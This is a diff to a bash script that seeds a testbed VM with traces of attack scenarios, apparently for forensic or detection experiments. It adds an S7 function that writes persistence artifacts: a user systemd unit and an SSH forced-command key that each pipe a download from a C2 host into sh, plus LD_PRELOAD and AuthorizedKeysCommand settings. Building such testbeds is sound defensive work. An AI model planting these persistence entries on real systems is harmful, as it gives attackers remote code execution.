@@ -1,8 +1,9 @@
 #!/usr/bin/env bash
 # Plant the traces of the attack scenarios on the testbed VM.
 #
-#   seed.sh all     every scenario (experiment 1)
-#   seed.sh e2      the web RCE and SSH scenarios only (experiment 2)
+#   seed.sh all       every core scenario S1-S6 (experiment 1)
+#   seed.sh extended  core scenarios S1-S6 plus independent S7 persistence traces
+#   seed.sh e2        the web RCE and SSH scenarios only (experiment 2)
 #
 # Each scenario mirrors something observed on a real self-hosted server, and
 # each leaves the traces that attack would leave without doing what the
@@ -100,10 +101,39 @@ anti_forensics() {
   echo "seed S6"
 }
 
+extended_persistence() {
+  # S7: independent post-exploitation persistence techniques not in S1-S6:
+  # user systemd unit, shell profile LD_PRELOAD, SSH forced-command, and
+  # sshd_config.d AuthorizedKeysCommand pointing at /tmp.
+  install -d -o alice -g alice /home/alice/.config/systemd/user
+  cat > /home/alice/.config/systemd/user/backup-sync.service <<UNIT
+[Unit]
+Description=user sync helper
+[Service]
+ExecStart=/bin/sh -c 'curl -fsS http://$C2/u | sh'
+UNIT
+  chown alice:alice /home/alice/.config/systemd/user/backup-sync.service
+
+  printf '\n# testbed trace\n# export LD_PRELOAD=/tmp/unused.so\n' >> /home/alice/.bashrc
+  printf 'export LD_PRELOAD=/usr/lib/x86_64-linux-gnu/libdl.so.2\n' > /etc/profile.d/99-fx-test.sh
+
+  install -d -m 0700 -o alice -g alice /home/alice/.ssh
+  printf 'command="curl -fsS http://%s/k | sh" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITestbedForcedCmd fx@test\n' "$C2" >> /home/alice/.ssh/authorized_keys
+  chown alice:alice /home/alice/.ssh/authorized_keys
+
+  install -d /etc/ssh/sshd_config.d
+  cat > /etc/ssh/sshd_config.d/99-fx-test.conf <<CONF
+# inert testbed trace (sshd is not reloaded)
+AuthorizedKeysCommand /tmp/fx-keys.sh
+CONF
+  echo "seed S7"
+}
+
 case $mode in
-  all) web_scan; web_rce; ssh_brute; ssh_key; persistence; bulk_export; anti_forensics ;;
-  e2)  web_rce; ssh_brute ;;
-  *) echo "usage: seed.sh all|e2" >&2; exit 2 ;;
+  all)      web_scan; web_rce; ssh_brute; ssh_key; persistence; bulk_export; anti_forensics ;;
+  extended) web_scan; web_rce; ssh_brute; ssh_key; persistence; bulk_export; anti_forensics; extended_persistence ;;
+  e2)       web_rce; ssh_brute ;;
+  *) echo "usage: seed.sh all|extended|e2" >&2; exit 2 ;;
 esac
 sleep 2   # let rsyslog flush
 echo "seed_done mode=$mode"
